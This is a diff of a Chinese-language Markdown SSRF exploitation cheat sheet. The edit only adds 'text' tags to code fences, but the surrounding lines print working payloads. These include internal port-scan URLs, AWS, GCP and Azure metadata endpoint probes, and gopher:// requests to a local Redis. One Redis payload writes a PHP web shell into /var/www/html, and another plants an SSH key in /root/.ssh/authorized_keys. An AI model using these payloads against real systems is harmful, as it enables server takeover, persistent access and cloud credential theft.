@@ -11,7 +11,7 @@
 
 ### 2. 内网端口扫描
 
-```
+```text
 ?url=http://192.168.1.1:80
 ?url=http://192.168.1.1:443
 ?url=http://192.168.1.1:22
@@ -24,7 +24,7 @@
 
 ### AWS利用
 
-```
+```text
 1. 探测元数据端点
    http://169.254.169.254/latest/meta-data/
 
@@ -36,7 +36,7 @@
 
 ### GCP利用
 
-```
+```text
 1. 探测元数据端点
    http://metadata.google.internal/computeMetadata/v1/
 
@@ -46,7 +46,7 @@
 
 ### Azure利用
 
-```
+```text
 1. 探测元数据端点
    http://169.254.169.254/metadata/instance?api-version=2021-02-01
 
@@ -59,19 +59,19 @@
 
 ### 1. 探测Redis
 
-```
+```text
 ?url=gopher://127.0.0.1:6379/_INFO
 ```
 
 ### 2. 写WebShell
 
-```
+```text
 gopher://127.0.0.1:6379/_SET%20shell%20%22%3C%3Fphp%20system%28%24_GET%5B%27cmd%27%5D%29%3B%3F%3E%22%0D%0A_CONFIG%20SET%20dir%20%2Fvar%2Fwww%2Fhtml%0D%0A_CONFIG%20SET%20dbfilename%20shell.php%0D%0A_SAVE
 ```
 
 ### 3. 写入SSH公钥
 
-```
+```text
 gopher://127.0.0.1:6379/_CONFIG%20SET%20dir%20%2Froot%2F.ssh%0D%0A_CONFIG%20SET%20dbfilename%20authorized_keys%0D%0A_SET%20sshkey%20%22ssh-rsa%20AAAAB...%22%0D%0A_SAVE
 ```
 
